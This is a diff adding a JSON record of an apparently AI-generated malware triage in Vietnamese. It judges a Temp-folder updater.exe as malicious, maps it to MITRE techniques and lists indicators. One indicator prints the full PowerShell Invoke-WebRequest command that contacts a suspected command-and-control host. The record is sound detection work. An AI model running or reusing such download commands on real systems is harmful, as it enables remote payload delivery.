@@ -1,0 +1,63 @@
+{
+  "model": "gemini-3.1-flash-lite",
+  "seed_key": "DESKTOP-6QEU3ND|{34310ace-0e5b-6b04-a600-000000000d00}",
+  "seed_score": 10,
+  "usage": {
+    "input_tokens": 2476,
+    "output_tokens": 1131
+  },
+  "verdict": "malicious",
+  "confidence": "high",
+  "summary": "Tiến trình updater.exe chạy từ thư mục Temp thực thi lệnh PowerShell để kết nối tới một máy chủ từ xa nhằm tải xuống dữ liệu. Hành vi này có dấu hiệu của việc triển khai mã độc hoặc thu thập thông tin từ máy chủ C2 nội bộ.",
+  "attack_chain": [
+    "P1 thực thi lệnh PowerShell để truy vấn tài nguyên từ địa chỉ IP 192.168.150.1 thông qua cổng 8000.",
+    "P1 thiết lập kết nối mạng tới 192.168.150.1."
+  ],
+  "benign_explanations": [
+    "Không có, việc tệp tin thực thi chạy từ thư mục Temp và tải tài nguyên qua mạng là hành vi không điển hình của ứng dụng hợp lệ."
+  ],
+  "techniques": [
+    {
+      "id": "T1059.001",
+      "name": "PowerShell",
+      "evidence": "P1 sử dụng tham số dòng lệnh PowerShell để thực thi Invoke-WebRequest."
+    },
+    {
+      "id": "T1105",
+      "name": "Ingress Tool Transfer",
+      "evidence": "P1 kết nối tới IP 192.168.150.1 cổng 8000 để thực hiện Invoke-WebRequest."
+    },
+    {
+      "id": "T1204.002",
+      "name": "Malicious File",
+      "evidence": "Tệp tin updater.exe thực thi từ thư mục người dùng có thể ghi Temp."
+    }
+  ],
+  "iocs": [
+    {
+      "type": "file_path",
+      "value": "C:\\Users\\REM\\AppData\\Local\\Temp\\updater.exe",
+      "process": "P1",
+      "note": "Tệp thực thi nằm trong thư mục Temp.",
+      "grounded": true,
+      "specific": true
+    },
+    {
+      "type": "command_line",
+      "value": "\"C:\\Users\\REM\\AppData\\Local\\Temp\\updater.exe\" -c \"Invoke-WebRequest http://192.168.150.1:8000 -UseBasicParsing | Out-Null\"",
+      "process": "P1",
+      "note": "Câu lệnh dùng để tải tệp từ máy chủ từ xa.",
+      "grounded": true,
+      "specific": true
+    },
+    {
+      "type": "ip",
+      "value": "192.168.150.1",
+      "process": "P1",
+      "note": "Địa chỉ IP máy chủ C2 được kết nối.",
+      "grounded": true,
+      "specific": true
+    }
+  ],
+  "warnings": []
+}
